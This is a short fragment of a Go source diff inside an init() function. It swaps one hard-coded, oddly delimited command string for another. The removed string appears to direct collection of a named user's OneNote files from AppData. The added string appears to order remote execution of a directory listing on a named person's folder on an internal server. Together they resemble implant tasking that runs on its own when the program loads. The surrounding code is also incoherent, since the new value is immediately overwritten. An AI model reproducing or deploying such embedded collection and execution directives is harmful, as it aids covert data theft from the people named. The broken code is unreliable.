@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`get_all`c:\Users\master\AppData\Local\Microsoft\OneNote\16.0\`one;onepkg;`^^_^^"
+                center = "^^_^^`exec`dir \\dd-svr\Users\JNH\Zhaohongmin\`^^_^^"
 		center = pos
 		
 		
